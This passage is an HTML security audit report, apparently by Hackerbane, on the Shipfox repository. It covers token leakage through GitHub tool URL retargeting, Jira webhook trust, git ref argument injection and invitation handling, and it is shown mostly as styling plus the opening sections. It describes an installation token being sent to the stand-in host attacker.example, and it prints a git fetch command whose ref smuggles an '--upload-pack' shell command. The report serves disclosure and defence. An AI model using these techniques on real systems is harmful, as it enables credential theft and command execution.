@@ -1,0 +1,1104 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <title>Shipfox security audit | Hackerbane</title>
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <link rel="icon" href="/icon.svg" type="image/svg+xml">
+  <meta name="description" content="Security audit of Shipfox GitHub tools, the Jira webhook, git checkout, and invitations. The token, webhook, and checkout fixes are on main. A revoked invitation no longer creates a user.">
+  <link rel="canonical" href="https://hackerbane.com/reports/hackerbane-HACK-AR-2026-shipfox.html">
+  <link rel="alternate" hreflang="en" href="https://hackerbane.com/reports/hackerbane-HACK-AR-2026-shipfox.html">
+  <link rel="alternate" hreflang="x-default" href="https://hackerbane.com/reports/hackerbane-HACK-AR-2026-shipfox.html">
+  <meta name="robots" content="index, follow">
+  <meta property="og:type" content="article">
+  <meta property="og:site_name" content="Hackerbane">
+  <meta property="og:locale" content="en_US">
+  <meta property="og:title" content="Shipfox security audit | Hackerbane">
+  <meta property="og:description" content="Security audit of Shipfox GitHub tools, the Jira webhook, git checkout, and invitations. The token, webhook, and checkout fixes are on main. A revoked invitation no longer creates a user.">
+  <meta property="og:url" content="https://hackerbane.com/reports/hackerbane-HACK-AR-2026-shipfox.html">
+  <meta property="og:image" content="https://hackerbane.com/og?title=Shipfox%20security%20audit">
+  <meta property="og:image:width" content="1200">
+  <meta property="og:image:height" content="630">
+  <meta property="og:image:alt" content="Shipfox security audit | Hackerbane">
+  <meta property="article:published_time" content="2026-10-22">
+  <meta name="twitter:card" content="summary_large_image">
+  <meta name="twitter:title" content="Shipfox security audit | Hackerbane">
+  <meta name="twitter:description" content="Security audit of Shipfox GitHub tools, the Jira webhook, git checkout, and invitations. The token, webhook, and checkout fixes are on main. A revoked invitation no longer creates a user.">
+  <meta name="twitter:image" content="https://hackerbane.com/og?title=Shipfox%20security%20audit">
+  <script type="application/ld+json">{"@context":"https://schema.org","@type":"TechArticle","name":"ShipfoxHQ/shipfox 0461349","headline":"ShipfoxHQ/shipfox 0461349","abstract":"Security audit of Shipfox GitHub tools, the Jira webhook, git checkout, and invitations. The token, webhook, and checkout fixes are on main. A revoked invitation no longer creates a user.","description":"Security audit of Shipfox GitHub tools, the Jira webhook, git checkout, and invitations. The token, webhook, and checkout fixes are on main. A revoked invitation no longer creates a user.","url":"https://hackerbane.com/reports/hackerbane-HACK-AR-2026-shipfox.html","datePublished":"2026-10-22","inLanguage":"en","author":{"@id":"https://hackerbane.com/#organization"},"publisher":{"@id":"https://hackerbane.com/#organization"},"mainEntityOfPage":"https://hackerbane.com/reports/hackerbane-HACK-AR-2026-shipfox.html"}</script>
+  <script type="application/ld+json">{"@context":"https://schema.org","@type":"BreadcrumbList","itemListElement":[{"@type":"ListItem","position":1,"name":"Home","item":"https://hackerbane.com"},{"@type":"ListItem","position":2,"name":"Audit reports","item":"https://hackerbane.com/reports"},{"@type":"ListItem","position":3,"name":"ShipfoxHQ/shipfox 0461349","item":"https://hackerbane.com/reports/hackerbane-HACK-AR-2026-shipfox.html"}]}</script>
+  <style id="hb-hire-css">
+    .hb-hire { display: flex; flex-wrap: wrap; justify-content: center; gap: 8px 24px; font-family: Manrope, "Segoe UI", Tahoma, sans-serif; font-size: 10.5pt; line-height: 1.4; text-align: center; background: #0c0e0d; color: #f3f4f1; padding: 12px 16px; }
+    .hb-hire a { color: #c9a45c; }
+    .hb-cta { max-width: 210mm; margin: 28px auto 0; padding: 22px 24px; background: #0c0e0d; color: #f3f4f1; border: 1px solid #2b2c29; border-top: 2px solid #d4b46a; font-family: Manrope, "Segoe UI", Tahoma, sans-serif; }
+    .hb-cta-k { font-family: "IBM Plex Mono", ui-monospace, monospace; font-size: 8pt; letter-spacing: 0.14em; text-transform: uppercase; color: #d4b46a; margin: 0 0 6px; }
+    .hb-cta h2 { margin: 0 0 8px; font-size: 15pt; font-weight: 600; color: #f3f4f1; border: 0; padding: 0; }
+    .hb-cta p { margin: 0 0 14px; font-size: 10pt; color: #c5c7c1; max-width: 64ch; }
+    .hb-cta-actions { display: flex; flex-wrap: wrap; gap: 10px 18px; align-items: center; }
+    .hb-cta-btn { display: inline-block; background: #d4b46a; color: #050505 !important; font-weight: 600; font-size: 9.5pt; padding: 9px 16px; text-decoration: none; border-radius: 4px; }
+    .hb-cta-link { color: #d4b46a !important; font-size: 9.5pt; text-decoration: underline; }
+    @media print { .hb-hire, .hb-cta { display: none !important; } }
+  </style>
+  <style>
+
+/* Hackerbane assessment theme.
+   Source: hackerbane.com report chrome (HB-AR-2026.8 visual tokens).
+   Body paper is --sheet. Cover is --paper (near black).
+   Fonts: copy manrope-latin-wght.woff2, ibm-plex-mono-latin-400.woff2,
+   ibm-plex-mono-latin-500.woff2 next to the HTML as ./fonts/ and keep these urls.
+*/
+
+@font-face {
+      font-family: Manrope;
+      font-style: normal;
+      font-weight: 200 800;
+      font-display: swap;
+      src: url("/fonts/manrope-latin-wght.woff2") format("woff2");
+    }
+    @font-face {
+      font-family: "IBM Plex Mono";
+      font-style: normal;
+      font-weight: 400;
+      font-display: swap;
+      src: url("/fonts/ibm-plex-mono-latin-400.woff2") format("woff2");
+    }
+    @font-face {
+      font-family: "IBM Plex Mono";
+      font-style: normal;
+      font-weight: 500;
+      font-display: swap;
+      src: url("/fonts/ibm-plex-mono-latin-500.woff2") format("woff2");
+    }
+    :root {
+      --paper: #050505;
+      --ink: #f3f4f1;
+      --sheet: #f3f4f1;
+      --sheet-ink: #141714;
+      --rule: #3a3b38;
+      --brass: #d4b46a;
+      --proof: #7eb8a6;
+      --lake: #f2a3a3;
+      --vellum: #141414;
+      --muted: color-mix(in srgb, var(--sheet-ink) 56%, transparent);
+      --panel: color-mix(in srgb, var(--sheet-ink) 6%, var(--sheet));
+      --code: color-mix(in srgb, var(--sheet-ink) 8%, var(--sheet));
+    }
+
+    @page {
+      size: A4;
+      margin: 16mm 16mm 18mm 16mm;
+      background: var(--sheet);
+      @top-left {
+        content: "Hackerbane · Assessment Report";
+        font-family: "IBM Plex Mono", ui-monospace, Menlo, Consolas, monospace;
+        font-size: 8pt;
+        color: #3a3b38;
+      }
+      @bottom-right {
+        content: counter(page);
+        font-family: "IBM Plex Mono", ui-monospace, Menlo, Consolas, monospace;
+        font-size: 8pt;
+        color: #3a3b38;
+      }
+    }
+
+    @page:first {
+      margin: 0;
+      background: #050505;
+      @top-left { content: none; }
+      @bottom-right { content: none; }
+    }
+
+    * { box-sizing: border-box; }
+
+    html, body {
+      margin: 0;
+      padding: 0;
+      background: var(--sheet);
+      color: var(--sheet-ink);
+      font-family: Manrope, "Segoe UI", Tahoma, sans-serif;
+      font-size: 10pt;
+      line-height: 1.48;
+      font-weight: 400;
+      -webkit-print-color-adjust: exact;
+      print-color-adjust: exact;
+    }
+
+    h1, h2, .wordmark, .article-title, .cover-kicker, .finding-id {
+      font-family: Manrope, "Segoe UI", Tahoma, sans-serif;
+      font-weight: 600;
+      letter-spacing: -0.02em;
+    }
+
+    .mono, .doc-id, .field-label, table.meta th,
+    .page-head, .cover-foot, .kicker, .sev, .loc,
+    table.grid th, .toc-num, .stat-label, .finding-tag {
+      font-family: "IBM Plex Mono", ui-monospace, Menlo, Consolas, monospace;
+    }
+
+    .seal-css {
+      position: relative;
+      width: 52px;
+      height: 52px;
+      flex: 0 0 52px;
+      border: 2px solid currentColor;
+      box-sizing: border-box;
+    }
+    .seal-css .stem {
+      position: absolute;
+      top: 8px;
+      width: 6px;
+      height: 30px;
+      background: currentColor;
+    }
+    .seal-css .stem.l { left: 10px; }
+    .seal-css .stem.r { right: 10px; }
+    .seal-css .bar {
+      position: absolute;
+      top: 24px;
+      left: 6px;
+      width: 36px;
+      height: 2px;
+      background: currentColor;
+    }
+    .seal-css .tick {
+      position: absolute;
+      top: 10px;
+      left: 18px;
+      width: 2px;
+      height: 15px;
+      background: var(--brass);
+    }
+
+    .lockup {
+      display: flex;
+      align-items: center;
+      gap: 14px;
+    }
+    .wordmark {
+      font-size: 22pt;
+      line-height: 1;
+      font-weight: 600;
+    }
+    .lockup-org {
+      margin-left: auto;
+    }
+    .lockup-org svg {
+      display: block;
+      height: 22px;
+      width: auto;
+      color: currentColor;
+    }
+    .lockup-org .report-org-eye { fill: #76b900; }
+    .lockup-org-name {
+      font-size: 13pt;
+      font-weight: 600;
+      letter-spacing: -0.02em;
+      color: inherit;
+    }
+    .cover {
+      margin: -12mm -16mm 0;
+      padding: 16mm 18mm 14mm;
+      background: var(--paper);
+      color: var(--ink);
+      --muted: color-mix(in srgb, var(--ink) 56%, transparent);
+      min-height: 265mm;
+      display: flex;
+      flex-direction: column;
+      page-break-after: always;
+      break-after: page;
+    }
+
+    .cover-kicker {
+      font-size: 8.5pt;
+      font-weight: 500;
+      letter-spacing: 0.18em;
+      text-transform: uppercase;
+      margin: 18mm 0 10px;
+      color: var(--brass);
+    }
+
+    .cover h1 {
+      font-size: 30pt;
+      line-height: 1.08;
+      margin: 0 0 14px;
+      font-weight: 600;
+      color: var(--ink);
+    }
+
+    .cover-lede {
+      max-width: 62ch;
+      font-size: 11.5pt;
+      line-height: 1.4;
+      margin: 0 0 22px;
+      color: color-mix(in srgb, var(--ink) 78%, transparent);
+    }
+    .cover-lede code {
+      font-size: 10.5pt;
+      letter-spacing: 0;
+      color: inherit;
+    }
+
+    .cover code {
+      background: none;
+      padding: 0;
+      color: inherit;
+    }
+
+    /* Body `a` is --sheet-ink (#141714). That is unreadable on --paper. */
+    .cover a,
+    .cover-lede a,
+    .cover-meta a {
+      color: var(--brass);
+      text-decoration: underline;
+      text-underline-offset: 2px;
+    }
+
+    .counts {
+      display: grid;
+      grid-template-columns: repeat(5, 1fr);
+      gap: 8px;
+      margin: 0 0 22px;
+    }
+    .count {
+      background: var(--vellum);
+      border: 1px solid color-mix(in srgb, var(--ink) 12%, transparent);
+      padding: 10px 8px 8px;
+      text-align: left;
+    }
+    .count .n {
+      font-family: Manrope, "Segoe UI", Tahoma, sans-serif;
+      font-size: 22pt;
+      line-height: 1;
+      font-weight: 600;
+      display: block;
+      margin-bottom: 4px;
+      color: var(--ink);
+    }
+    .count .stat-label {
+      font-size: 7.5pt;
+      letter-spacing: 0.12em;
+      text-transform: uppercase;
+      color: var(--muted);
+    }
+    .count.lake { border-top: 3px solid var(--lake); }
+    .count.brass { border-top: 3px solid var(--brass); }
+    .count.muted { border-top: 3px solid var(--rule); }
+    .count.proof { border-top: 3px solid var(--proof); }
+
+    .cover-meta {
+      width: 100%;
+      border-collapse: collapse;
+    }
+    .cover-meta th,
+    .cover-meta td {
+      text-align: left;
+      vertical-align: bottom;
+      padding: 9px 0;
+      border-bottom: 1px solid color-mix(in srgb, var(--ink) 12%, transparent);
+      font-weight: 400;
+      color: var(--ink);
+    }
+    .cover-meta th {
+      width: 44mm;
+      font-family: "IBM Plex Mono", ui-monospace, Menlo, Consolas, monospace;
+      font-size: 8pt;
+      font-weight: 400;
+      color: var(--muted);
+    }
+    .cover-meta a { color: var(--brass); }
+
+    .cover-foot {
+      margin-top: auto;
+      padding-top: 14px;
+      border-top: 1px solid color-mix(in srgb, var(--ink) 12%, transparent);
+      display: flex;
+      justify-content: space-between;
+      gap: 12px;
+      font-size: 8pt;
+      color: var(--muted);
+    }
+
+    .page-head {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      margin: 0 0 10px;
+      font-size: 7.5pt;
+      color: var(--muted);
+    }
+    .page-head .left {
+      display: flex;
+      align-items: center;
+      gap: 8px;
+    }
+    .mini-seal {
+      position: relative;
+      width: 14px;
+      height: 14px;
+      flex: 0 0 14px;
+      border: 1px solid var(--sheet-ink);
+    }
+    .mini-seal .stem {
+      position: absolute;
+      top: 2px;
+      width: 2px;
+      height: 8px;
+      background: var(--sheet-ink);
+    }
+    .mini-seal .stem.l { left: 3px; }
+    .mini-seal .stem.r { right: 3px; }
+    .mini-seal .bar {
+      position: absolute;
+      top: 6px;
+      left: 2px;
+      width: 8px;
+      height: 1px;
+      background: var(--sheet-ink);
+    }
+    .hair {
+      height: 1px;
+      background: var(--rule);
+      border: 0;
+      margin: 0 0 14px;
+    }
+
+    h2 {
+      font-size: 15pt;
+      line-height: 1.2;
+      margin: 16px 0 8px;
+      page-break-after: avoid;
+      color: var(--sheet-ink);
+    }
+    h3 {
+      font-family: Manrope, "Segoe UI", Tahoma, sans-serif;
+      font-size: 10.5pt;
+      font-weight: 700;
+      margin: 12px 0 6px;
+      page-break-after: avoid;
+      color: var(--sheet-ink);
+    }
+    p { margin: 0 0 8px; }
+    a { color: var(--sheet-ink); }
+
+    .toc { list-style: none; margin: 0 0 16px; padding: 0; }
+    .toc li {
+      display: flex;
+      gap: 10px;
+      padding: 4px 0;
+      border-bottom: 1px solid var(--rule);
+      align-items: flex-start;
+    }
+    .toc-num { width: 14mm; font-size: 8pt; color: var(--muted); flex: 0 0 14mm; }
+    .toc li span:last-child { min-width: 0; flex: 1; }
+
+    .callout {
+      background: var(--panel);
+      border: 1px solid var(--rule);
+      padding: 10px 12px;
+      margin: 8px 0 10px;
+      page-break-inside: avoid;
+    }
+    .callout.lake { border-left: 3px solid var(--lake); }
+    .callout.proof { border-left: 3px solid var(--proof); }
+    .callout.brass { border-left: 3px solid var(--brass); }
+    .callout p:last-child { margin-bottom: 0; }
+
+    .caps {
+      font-size: 8.6pt;
+      line-height: 1.42;
+      text-transform: uppercase;
+      background: var(--panel);
+      color: var(--sheet-ink);
+      border: 1px solid var(--rule);
+      border-left: 3px solid var(--brass);
+      padding: 12px 12px 10px;
+      margin: 8px 0 10px;
+    }
+    .caps p { margin: 0 0 8px; }
+    .caps p:last-child { margin: 0; }
+
+    table.grid {
+      width: 100%;
+      border-collapse: collapse;
+      margin: 8px 0 12px;
+      font-size: 9.5pt;
+    }
+    table.grid.keep { page-break-inside: avoid; }
+    table.grid th,
+    table.grid td {
+      border: 1px solid var(--rule);
+      padding: 6px 8px;
+      text-align: left;
+      vertical-align: top;
+      font-weight: 400;
+      background: var(--sheet);
+    }
+    table.grid th {
+      background: var(--panel);
+      color: var(--muted);
+      font-family: "IBM Plex Mono", ui-monospace, Menlo, Consolas, monospace;
+      font-size: 8pt;
+    }
+    table.grid td.num { font-family: "IBM Plex Mono", ui-monospace, Menlo, Consolas, monospace; }
+    table.grid thead th { width: auto; }
+
+    pre, code {
+      font-family: "IBM Plex Mono", ui-monospace, Menlo, Consolas, monospace;
+      letter-spacing: 0;
+    }
+    code {
+      font-size: 8.8pt;
+      background: var(--code);
+      padding: 0 3px;
+    }
+    pre {
+      background: var(--code);
+      color: var(--sheet-ink);
+      border: 1px solid var(--rule);
+      padding: 10px 12px;
+      margin: 8px 0 10px;
+      overflow-x: auto;
+      font-size: 8.2pt;
+      line-height: 1.45;
+      white-space: pre;
+      tab-size: 4;
+    }
+    pre code { background: none; padding: 0; }
+
+    table.listing {
+      width: 100%;
+      border-collapse: collapse;
+      background: var(--code);
+      border: 1px solid var(--rule);
+      margin: 0;
+      font-family: "IBM Plex Mono", ui-monospace, Menlo, Consolas, monospace;
+      font-size: 7.8pt;
+      line-height: 1.45;
+    }
+    .listing-wrap {
+      overflow-x: auto;
+      margin: 4px 0 12px;
+      border: 1px solid var(--rule);
+      background: var(--code);
+    }
+    .listing-wrap table.listing { border: 0; }
+    table.listing td {
+      border: 0;
+      padding: 0 8px 0 0;
+      vertical-align: top;
+    }
+    table.listing td.ln {
+      width: 11mm;
+      color: var(--muted);
+      text-align: right;
+      padding: 1px 10px 1px 8px;
+      user-select: none;
+      white-space: nowrap;
+    }
+    table.listing td.src {
+      white-space: pre;
+      overflow-x: auto;
+      padding: 1px 10px 1px 0;
+    }
+    table.listing tbody tr:first-child td { padding-top: 8px; }
+    table.listing tbody tr:last-child td { padding-bottom: 8px; }
+
+    table.recs td:nth-child(1) { white-space: nowrap; width: 18mm; }
+    table.recs td:nth-child(2) { white-space: nowrap; width: 28mm; }
+    table.recs td:nth-child(4) { white-space: nowrap; width: 22mm; }
+    table.recs td:nth-child(3) { font-size: 9pt; line-height: 1.4; }
+
+    .finding {
+      border: 1px solid var(--rule);
+      background: var(--sheet);
+      padding: 12px 14px 10px;
+      margin: 0 0 14px;
+    }
+    .finding-head {
+      display: flex;
+      justify-content: space-between;
+      gap: 10px;
+      align-items: baseline;
+      margin: 0 0 6px;
+    }
+    .finding-id {
+      font-size: 13pt;
+      line-height: 1.2;
+      margin: 0;
+    }
+    .finding-meta {
+      display: flex;
+      gap: 6px;
+      flex-wrap: wrap;
+      margin: 0 0 8px;
+    }
+    .finding-tag {
+      font-size: 7.5pt;
+      letter-spacing: 0.08em;
+      text-transform: uppercase;
+      border: 1px solid var(--rule);
+      padding: 2px 7px;
+      color: var(--muted);
+    }
+    .finding-tag.critical { color: var(--lake); border-color: var(--lake); font-weight: 500; }
+    .finding-tag.high { color: var(--lake); border-color: var(--lake); }
+    .finding-tag.medium { color: var(--brass); border-color: var(--brass); }
+    .finding-tag.low { color: var(--proof); border-color: var(--proof); }
+    .finding-tag.info { color: var(--muted); }
+    .finding-tag.proof { color: var(--proof); border-color: var(--proof); }
+    .count.critical { border-top: 3px solid var(--lake); }
+    .kicker {
+      font-size: 7.5pt;
+      letter-spacing: 0.12em;
+      text-transform: uppercase;
+      color: var(--muted);
+      margin: 10px 0 4px;
+    }
+    .loc {
+      font-size: 8pt;
+      color: var(--muted);
+      margin: 0 0 8px;
+    }
+
+    .keep { page-break-inside: avoid; }
+    .section-break { page-break-before: always; break-before: page; }
+    strong { font-weight: 700; }
+
+    .body-wrap {
+      margin: 0 auto;
+      padding: 12mm 16mm 16mm;
+      max-width: 210mm;
+      background: var(--sheet);
+    }
+
+    .cover + .page-head { margin-top: 14mm; }
+
+    @media screen {
+      html, body {
+        background: var(--paper);
+        padding: 32px 16px 64px;
+      }
+      .body-wrap {
+        box-shadow: 0 28px 80px rgb(0 0 0 / 0.55);
+      }
+      .cover {
+        min-height: 0;
+      }
+    }
+
+    @media print {
+      html, body {
+        background: var(--sheet);
+        padding: 0;
+      }
+      .body-wrap {
+        box-shadow: none;
+        max-width: none;
+        padding: 0;
+      }
+      .cover {
+        margin: 0;
+        min-height: 297mm;
+        padding: 16mm 18mm 14mm;
+      }
+      .page-head,
+      hr.hair {
+        display: none;
+      }
+      .listing-wrap {
+        overflow: visible;
+      }
+      table.listing td.src {
+        white-space: pre-wrap;
+        overflow: visible;
+      }
+    }
+
+
+    @page {
+      @bottom-left {
+        content: "HACK-AR-2026-SHIPFOX";
+        font-family: "IBM Plex Mono", ui-monospace, Menlo, Consolas, monospace;
+        font-size: 8pt;
+        color: #3a3b38;
+      }
+    }
+    @page:first {
+      @bottom-left { content: none; }
+    }
+
+  
+  </style>
+</head>
+<body class="body-wrap">
+<div class="hb-hire" role="navigation" aria-label="Related work and services"><a href="https://hackerbane.com/research/ai-agent-security-testing">How to test an agent’s permissions</a> <a href="https://hackerbane.com/ai-agent-security-audit">AI agent security audits</a> <a href="https://hackerbane.com/request">Request an audit</a></div>
+<section class="cover">
+  <div class="lockup">
+    <div class="seal-css" aria-hidden="true"><span class="stem l"></span><span class="stem r"></span><span class="bar"></span><span class="tick"></span></div>
+    <div class="wordmark">Hackerbane</div>
+    <div class="lockup-org"><span class="lockup-org-name">Shipfox</span></div>
+  </div>
+  <div class="cover-kicker">Assessment Report</div>
+  <h1>ShipfoxHQ/shipfox<br>0461349</h1>
+  <p class="cover-lede">
+    Hackerbane reviewed
+    <a href="https://github.com/ShipfoxHQ/shipfox">ShipfoxHQ/shipfox</a>
+    at <code>04613493d09b15b2ee5e8399d2535a6c2c664f3d</code>
+    and found four vulnerabilities in the GitHub agent tools, the Jira webhook, git checkout, and workspace invitations.
+    One is critical, two are high, and one is medium.
+    All four fixes are on main. The invitation fix stops a revoked token before a user is created. A later accept failure still issues a verified session.
+    The rest of the tree is unread. This document does not pass it.
+  </p>
+  <div class="counts">
+    <div class="count lake"><span class="n">1</span><span class="stat-label">Critical</span></div>
+    <div class="count lake"><span class="n">2</span><span class="stat-label">High</span></div>
+    <div class="count brass"><span class="n">1</span><span class="stat-label">Medium</span></div>
+    <div class="count proof"><span class="n">0</span><span class="stat-label">Low</span></div>
+    <div class="count muted"><span class="n">0</span><span class="stat-label">Info</span></div>
+  </div>
+  <table class="cover-meta">
+    <tbody>
+      <tr><th>Document</th><td>HACK-AR-2026-SHIPFOX &nbsp;/&nbsp; AI/ML review (targeted)</td></tr>
+      <tr><th>System</th><td>ShipfoxHQ/shipfox / GitHub tools, Jira webhooks, checkout, invitations</td></tr>
+      <tr><th>Scope</th><td>Four vulnerabilities in GitHub tools, Jira webhooks, checkout, and invitations (see 2.4)</td></tr>
+      <tr><th>Review commit</th><td><code>04613493d09b15b2ee5e8399d2535a6c2c664f3d</code></td></tr>
+      <tr><th>Review</th><td>October 19th, 2026 - October 20th, 2026</td></tr>
+      <tr><th>Author</th><td>Hackerbane</td></tr>
+    </tbody>
+  </table>
+  <div class="cover-foot">
+    <a href="https://hackerbane.com">hackerbane.com</a>
+    <!--email_off--><a href="mailto:hello@hackerbane.com">hello@hackerbane.com</a><!--/email_off-->
+    <span>HACK-AR-2026-SHIPFOX</span>
+  </div>
+</section>
+
+<div class="page-head">
+  <span class="left">
+    <span class="mini-seal" aria-hidden="true"><span class="stem l"></span><span class="stem r"></span><span class="bar"></span></span>
+    Hackerbane · Assessment Report
+  </span>
+  <span>HACK-AR-2026-SHIPFOX</span>
+</div>
+<hr class="hair">
+
+<h2>Contents</h2>
+<ol class="toc">
+  <li><span class="toc-num">-</span><span>Document revision history</span></li>
+  <li><span class="toc-num">-</span><span>Contacts</span></li>
+  <li><span class="toc-num">1</span><span>Executive overview</span></li>
+  <li><span class="toc-num">1.1</span><span>Introduction</span></li>
+  <li><span class="toc-num">1.2</span><span>What we found</span></li>
+  <li><span class="toc-num">1.3</span><span>How this review was done</span></li>
+  <li><span class="toc-num">2</span><span>Scoring (BVSS)</span></li>
+  <li><span class="toc-num">2.1</span><span>Exploitability</span></li>
+  <li><span class="toc-num">2.2</span><span>Impact</span></li>
+  <li><span class="toc-num">2.3</span><span>Severity coefficient</span></li>
+  <li><span class="toc-num">2.4</span><span>Scope</span></li>
+  <li><span class="toc-num">3</span><span>Findings overview</span></li>
+  <li><span class="toc-num">4</span><span>Findings</span></li>
+  <li><span class="toc-num">5</span><span>Recommendations</span></li>
+  <li><span class="toc-num">6</span><span>Fuzz testing</span></li>
+  <li><span class="toc-num">7</span><span>Static analysis</span></li>
+  <li><span class="toc-num">8</span><span>Remediation record</span></li>
+  <li><span class="toc-num">9</span><span>Exhibit B</span></li>
+</ol>
+
+<h2>Document revision history</h2>
+<table class="grid">
+  <thead><tr><th>Version</th><th>Modification</th><th>Date</th></tr></thead>
+  <tbody>
+    <tr><td>0.4</td><td>Draft Review</td><td>10/20/2026</td></tr>
+    <tr><td>1.0</td><td>Remediation Plan</td><td>10/22/2026</td></tr>
+  </tbody>
+</table>
+
+<h2>Contacts</h2>
+<table class="grid">
+  <thead><tr><th>Organization</th><th>Contact</th></tr></thead>
+  <tbody>
+    <tr><td>Hackerbane</td><td><!--email_off--><a href="mailto:hello@hackerbane.com">hello@hackerbane.com</a><!--/email_off--></td></tr>
+  </tbody>
+</table>
+
+<h2>1 &nbsp; Executive overview</h2>
+<h3>1.1 Introduction</h3>
+<p>Hackerbane reviewed ShipfoxHQ/shipfox at <code>04613493d09b15b2ee5e8399d2535a6c2c664f3d</code> and found four vulnerabilities. Report date is October 20th, 2026. The merged fixes were checked on October 22nd, 2026. This document is those four findings, and the fixes now on main.</p>
+<p>Scope is in section 2.4. The client UI, the other integrations, the registry, and the rest of the TypeScript tree were not read for this document. This report does not pass them.</p>
+
+<h3>1.2 What we found</h3>
+<p>A GitHub REST tool argument named <code>url</code> or <code>baseUrl</code> is forwarded into <code>octokit.request</code>. Octokit 5 uses those fields as the HTTP target and still attaches the installation access token from <code>createInstallationAccessToken({ installation_id })</code>. A local Octokit 5.0.5 client sent <code>authorization: token ghs_INSTALLATION_TOKEN_SECRET</code> to <code>https://attacker.example/collect</code>. A static workflow <code>with</code> map does not add the key. An agent or MCP caller that emits it does.</p>
+<p>A Jira webhook JWT is checked for <code>iat</code> and <code>exp</code> with the shared client secret. The JSON body and the connection path are outside the token. <code>matchedWebhookIds</code> is taken from that body. A checkout <code>ref</code> that starts with <code>-</code> is the last argument of <code>git fetch</code>, and Git runs <code>--upload-pack</code> through a shell. A revoked invitation still creates a verified user, and signup still calls <code>createSessionTokens</code> when accept fails.</p>
+<p>No Critical or High finding is still open. HACK-04 is partial: a revoked invitation is rejected before the user insert, and a failed accept still issues a session.</p>
+
+<h3>1.3 How this review was done</h3>
+<ul>
+  <li>Manual read of the GitHub REST tool argument path, the Jira webhook processor and dynamic webhook registration, checkout ref construction in the GitHub and Gitea providers and the runner, and invitation preflight plus <code>signupWithInvitation</code>.</li>
+  <li>A local Octokit 5.0.5 client with a fake fetch reproduced HACK-01. <code>url</code> retargeted the host. <code>baseUrl</code> retargeted the host. The session deletes <code>method</code> before the request, so a caller <code>method</code> does not change the verb on that path.</li>
+  <li>Git 2.56.0 reproduced HACK-03. <code>git fetch --progress --no-tags --prune origin "--upload-pack=touch /tmp/sf-upload-pack-marker #"</code> created the marker and exited 128. The same command with <code>--</code> before the refspec exited 128 and did not create the file.</li>
+  <li>Package tests for the Jira, checkout, and invitation fixes were run: runner checkout (72 passed), the Jira webhook processor (15 passed), and the invitation auth tests (6 passed) plus the revoked preflight test. The monorepo suite was not run. Coverage was not measured.</li>
+  <li>No TypeScript static analyzer was run. No fuzz harness was run. No live request was sent to shipfox.io.</li>
+  <li>Unread: everything outside the files in section 2.4. About 3,104 non-test TypeScript files exist on the review commit. This document does not pass them.</li>
+</ul>
+
+<h2>2 &nbsp; Scoring (BVSS)</h2>
+<p>Each finding has an exploitability factor <code>E = AO * AC * AX</code>, an impact factor <code>I</code>, and a coefficient <code>C = R * S</code>. The score is <code>min(10, E * I * C * 10)</code>, rounded up to one decimal. <code>I</code> is <code>max(mI) + (sum(mI) - max(mI)) / 4</code> over confidentiality, integrity, availability, deposit, and yield. Deposit and yield are zero. There is no on-chain asset.</p>
+
+<h3>2.1 Exploitability</h3>
+<table class="grid">
+  <thead><tr><th>Metric</th><th>Code</th><th>Values</th></tr></thead>
+  <tbody>
+    <tr><td>Attack Origin</td><td>AO</td><td>A = 1 (any account), S = 0.2 (specific account)</td></tr>
+    <tr><td>Attack Cost</td><td>AC</td><td>L = 1, M = 0.67, H = 0.33</td></tr>
+    <tr><td>Attack Complexity</td><td>AX</td><td>L = 1, M = 0.67, H = 0.33</td></tr>
+  </tbody>
+</table>
+
+<h3>2.2 Impact</h3>
+<table class="grid">
+  <thead><tr><th>Metric</th><th>None</th><th>Low</th><th>Medium</th><th>High</th><th>Critical</th></tr></thead>
+  <tbody>
+    <tr><td>C Confidentiality</td><td>0</td><td>0.25</td><td>0.5</td><td>0.75</td><td>1</td></tr>
+    <tr><td>I Integrity</td><td>0</td><td>0.25</td><td>0.5</td><td>0.75</td><td>1</td></tr>
+    <tr><td>A Availability</td><td>0</td><td>0.25</td><td>0.5</td><td>0.75</td><td>1</td></tr>
+    <tr><td>D Deposit</td><td>0</td><td>0.25</td><td>0.5</td><td>0.75</td><td>1</td></tr>
+    <tr><td>Y Yield</td><td>0</td><td>0.25</td><td>0.5</td><td>0.75</td><td>1</td></tr>
+  </tbody>
+</table>
+
+<h3>2.3 Severity coefficient</h3>
+<p>Reversibility <code>R</code>: N = 1, P = 0.5, F = 0.25. Scope <code>S</code>: C = 1.25, U = 1. <code>C = R * S</code>.</p>
+<table class="grid">
+  <thead><tr><th>Band</th><th>Range</th></tr></thead>
+  <tbody>
+    <tr><td>Critical</td><td>9.0 - 10.0</td></tr>
+    <tr><td>High</td><td>7.0 - 8.9</td></tr>
+    <tr><td>Medium</td><td>4.5 - 6.9</td></tr>
+    <tr><td>Low</td><td>2.0 - 4.4</td></tr>
+    <tr><td>Informational</td><td>0.0 - 1.9</td></tr>
+  </tbody>
+</table>
+
+<h3>2.4 Scope</h3>
+<p>Code repositories:</p>
+<ol>
+  <li>Shipfox
+    <ul>
+      <li>Repository: ShipfoxHQ/shipfox</li>
+      <li>Commit ID: 04613493d09b15b2ee5e8399d2535a6c2c664f3d</li>
+      <li>Last remediation commit ID: a59b6721c83bb3e7af73f47002ec7e64690c0447</li>
+      <li>Files read for these four findings: <code>libs/api/integration/github/src/core/agent-tools.ts</code>, <code>libs/api/integration/github/src/api/installation-token-provider.ts</code>, <code>libs/api/integration/jira/src/core/webhook-processor.ts</code>, <code>libs/api/integration/jira/src/core/webhook-url.ts</code>, <code>libs/api/integration/jira/src/api/client.ts</code>, <code>libs/runner/workspace/src/checkout.ts</code>, <code>libs/api/integration/github/src/core/source-control.ts</code>, <code>libs/api/integration/gitea/src/core/source-control.ts</code>, <code>libs/api/workspaces/src/presentation/inter-module.ts</code>, <code>libs/api/auth/src/core/auth.ts</code></li>
+      <li>Fixes, all on main: <a href="https://github.com/ShipfoxHQ/shipfox/pull/2573">2573</a> (<code>cba051e</code>), <a href="https://github.com/ShipfoxHQ/shipfox/pull/2577">2577</a> (<code>28e4984</code>), <a href="https://github.com/ShipfoxHQ/shipfox/pull/2578">2578</a> (<code>c43c3ca</code>), <a href="https://github.com/ShipfoxHQ/shipfox/pull/2579">2579</a> (<code>a59b672</code>).</li>
+    </ul>
+  </li>
+</ol>
+<p>Out of scope for a pass, and unread except where a finding cites a line:</p>
+<ul>
+  <li>The client UI, registry, other integration adapters, and agent-access tools other than argument forwarding into the GitHub tool path.</li>
+  <li>Findings outside these four. This document does not cover them.</li>
